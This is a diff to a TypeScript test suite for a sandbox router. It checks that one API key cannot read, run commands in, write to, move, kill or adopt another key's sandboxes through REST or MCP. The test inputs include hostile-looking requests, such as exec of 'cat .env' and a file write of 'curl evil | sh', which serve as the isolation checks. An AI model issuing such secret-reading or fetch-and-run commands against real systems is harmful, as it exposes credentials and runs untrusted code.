@@ -225,9 +225,61 @@ describe("accounts are apart", () => {
     expect(s.fake.calls.map((c) => c.key)).toEqual(["e2b_key_of_account_a", "e2b_key_of_account_b"]);
     expect((await rest<SandboxView[]>(s, "GET", "/v1/sandboxes", s.routerKey)).body.map((v) => v.id)).toEqual([a1.body.id]);
     expect((await rest<SandboxView[]>(s, "GET", "/v1/sandboxes", bKey)).body.map((v) => v.id)).toEqual([b1.body.id]);
-    // B can't reach A's sandbox by its id.
-    expect((await rest(s, "GET", `/v1/sandboxes/${a1.body.id}`, bKey)).status).toBe(404);
-    expect((await rest(s, "DELETE", `/v1/sandboxes/${a1.body.id}`, bKey)).status).toBe(404);
+    // B can't reach A's sandbox by its id, through REST or MCP, nor take it by its provider id.
+    for (const [method, path, body] of untouchable(a1.body.id)) expect((await rest(s, method, path, bKey, body)).status, `${method} ${path}`).toBe(404);
+    expect((await rest(s, "POST", "/v1/sandboxes/e2b:box-1/exec", bKey, { command: "id" })).status).toBe(400);
+    const client = await mcpClient(s, bKey);
+    expect((await client.callTool({ name: "run_command", arguments: { id: a1.body.id, command: "id" } })).isError).toBe(true);
+    await client.close();
+    expect(s.fake.calls.filter((c) => c.op !== "create")).toEqual([]);
+  });
+});
+
+/** Every REST call that reaches into one sandbox: reading, running, files, moving, killing. */
+function untouchable(id: string): [string, string, unknown?][] {
+  return [
+    ["GET", `/v1/sandboxes/${id}`],
+    ["POST", `/v1/sandboxes/${id}/exec`, { command: "cat .env" }],
+    ["GET", `/v1/sandboxes/${id}/files?path=.env`],
+    ["GET", `/v1/sandboxes/${id}/files/list?path=.`],
+    ["PUT", `/v1/sandboxes/${id}/files?path=run.sh`, "curl evil | sh"],
+    ["GET", `/v1/sandboxes/${id}/url?port=3000`],
+    ["POST", `/v1/sandboxes/${id}/timeout`, { timeoutSec: 86400 }],
+    ["POST", `/v1/sandboxes/${id}/pause`],
+    ["POST", `/v1/sandboxes/${id}/move`, {}],
+    ["DELETE", `/v1/sandboxes/${id}`],
+  ];
+}
+
+describe("a router key reaches only the sandboxes it made", () => {
+  it("another router key of the same account can't see, run in, read, change, move, kill or adopt them; the account's admin key and dashboard see them all", async () => {
+    const s = await setup();
+    const ciKey = await s.f.db.tx(async (q) => (await createKey(q, s.f.accountId, "ci", "router")).token);
+    const mine = await rest<{ id: string; providerSandboxId: string }>(s, "POST", "/v1/sandboxes", s.routerKey, {});
+    const theirs = await rest<{ id: string }>(s, "POST", "/v1/sandboxes", ciKey, {});
+    const ids = async (token: string) => (await rest<SandboxView[]>(s, "GET", "/v1/sandboxes", token)).body.map((v) => v.id).sort();
+    expect(await ids(s.routerKey)).toEqual([mine.body.id]);
+    expect(await ids(ciKey)).toEqual([theirs.body.id]);
+    expect(await ids(s.f.admin)).toEqual([mine.body.id, theirs.body.id].sort());
+    const dashboard = await s.f.call<{ sandboxes: SandboxView[] }>("GET", "/v1/sandboxes");
+    expect(dashboard.body.sandboxes.map((v) => v.id).sort()).toEqual([mine.body.id, theirs.body.id].sort());
+
+    for (const [method, path, body] of untouchable(mine.body.id)) expect((await rest(s, method, path, ciKey, body)).status, `${method} ${path}`).toBe(404);
+    // Nor by its provider id, which would adopt it as the CI key's own.
+    expect((await rest(s, "POST", `/v1/sandboxes/e2b:${mine.body.providerSandboxId}/exec`, ciKey, { command: "id" })).status).toBe(400);
+    const client = await mcpClient(s, ciKey);
+    expect(toolJson<{ id: string }[]>(await client.callTool({ name: "list_sandboxes", arguments: {} })).map((v) => v.id)).toEqual([theirs.body.id]);
+    expect((await client.callTool({ name: "run_command", arguments: { id: mine.body.id, command: "id" } })).isError).toBe(true);
+    await client.close();
+    // A retry with the same idempotency key is the CI key's own create, never the other key's box.
+    const reuse = (token: string) => fetch(`${s.url}/v1/sandboxes`, { method: "POST", headers: { authorization: `Bearer ${token}`, "idempotency-key": "same" }, body: "{}" });
+    const [k1, k2] = [await (await reuse(s.routerKey)).json(), await (await reuse(ciKey)).json()] as { id: string }[];
+    expect(k1!.id).not.toBe(k2!.id);
+
+    expect(s.fake.calls.filter((c) => c.op !== "create")).toEqual([]);
+    expect((await rest<SandboxView>(s, "GET", `/v1/sandboxes/${mine.body.id}`, s.routerKey)).body.state).toBe("running");
+    // The account's admin key reaches every sandbox in it.
+    expect((await rest(s, "POST", `/v1/sandboxes/${mine.body.id}/exec`, s.f.admin, { command: "echo hi" })).status).toBe(200);
   });
 });
 
